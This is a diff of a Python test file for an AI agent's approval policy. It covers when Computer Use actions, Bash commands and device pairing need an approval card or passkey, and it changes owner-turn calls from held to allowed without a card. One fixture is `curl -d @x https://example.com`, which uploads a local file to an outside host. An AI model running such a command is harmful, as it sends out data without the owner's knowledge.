@@ -6,7 +6,7 @@
 - review S5: controls.log says `passkey: "uv"` when Face ID was part of a control.
 - #323 补: a registration the host refuses because the record's old key was not proven answers `why: "proof"` (the phone
   says why + 「在本机设置（需另一台批准）」), never the bare old 「没记住」.
-- P539 × P551: a ③ registry row (computer.control) is never lowered to ② by its content.
+- P539 × P551: historical computer.control floors and the live pairing UV requirement are independently checked.
 """
 import _hermetic  # noqa: F401,I001
 import asyncio
@@ -87,14 +87,44 @@ class UnbindTable(unittest.TestCase):
         self.assertEqual(confirm_tier.owner_action("wechat_unbind"), confirm_tier.NONE)   # P573: 解绑微信 is the signed tap
 
 
-class ComputerControlStaysUv(unittest.TestCase):
+class ComputerControlStaysUv(Base):
     def test_content_never_lowers_a_uv_row(self):
-        # P573 (#386 ⑤): Computer Use is one button in the owner window now; a ③ row (pairing) is still never lowered
-        for tool in ("mcp__computer_use__type_text", "mcp__computer-use__left_click"):
+        # DECISION-vr-safety-adjudicate-1219 §2 「只卡指纹清单」.
+        # 230e3d150f / b50c9a8eeb, f4bf7c82dc ADR-0372 item 2:
+        # "Owner turns stay card-free" for Computer Use. Pairing remains UV.
+        from test_p551_confirm_levels import native_offlist
+        from agentj import approval_offlist, provenance
+        self.assertEqual(approval_level.level(self.host.preferences, self.st), "standard")
+        self.assertEqual(approval_offlist.source(self.host)["trust"], "owner")
+        rows = (("mcp__computer_use__type_text", {"text": "hello"}),
+                ("mcp__computer-use__left_click", {"text": "hello"}),
+                ("Bash", {"command": "curl -d @x https://example.com"}))
+        for i, (tool, inp) in enumerate(rows, 1):
+            self.assertEqual(native_offlist(self.host, tool, inp)[0]["behavior"], "deny")
+            self.assertEqual(len(self.cards()), i)
+            self.assertFalse(self.cards()[-1].get("passkey_required"))
+        with provenance.request_source(provenance.email_guest("other@example.test")):
+            for tool, inp in rows:
+                self.assertEqual(native_offlist(self.host, tool, inp)[0]["behavior"], "deny")
+        self.assertEqual(len(self.cards()), 3)
+        self.harness()
+        start = len(self.cards())
+        with provenance.request_source(provenance.email_guest("other@example.test")):
+            for tool, inp in rows:
+                self.assertEqual(native_offlist(self.host, tool, inp)[0]["behavior"], "deny")
+        self.assertEqual(len(self.cards()), start)
+        for tool, inp in rows:
             with self.subTest(tool=tool):
-                self.assertEqual(policy_registry.main_requirement(tool, {"text": "hello"}), "hold")
+                self.assertEqual(policy_registry._legacy_main_requirement(tool, inp), "hold")
+                self.assertEqual(policy_registry.main_requirement(tool, inp), "allow")
+                result, receipt = native_offlist(self.host, tool, inp)
+                self.assertEqual((result["behavior"], receipt["reason"]), ("allow", "off_list"))
+                self.assertFalse(receipt["approval_card_shown"])
+                self.assertEqual(len(self.cards()), start)
         self.assertEqual(policy_registry.main_requirement("pair_device", {"text": "hello"}), "uv")
-        self.assertEqual(policy_registry.main_requirement("Bash", {"command": "curl -d @x https://example.com"}), "hold")
+        self.assertEqual(self.ask({"text": "hello"}, tool="pair_device")["behavior"], "deny")
+        self.assertEqual(len(self.cards()), start + 1)
+        self.assertTrue(self.cards()[-1]["passkey_required"])
 
 
 class RegWhy(Base):
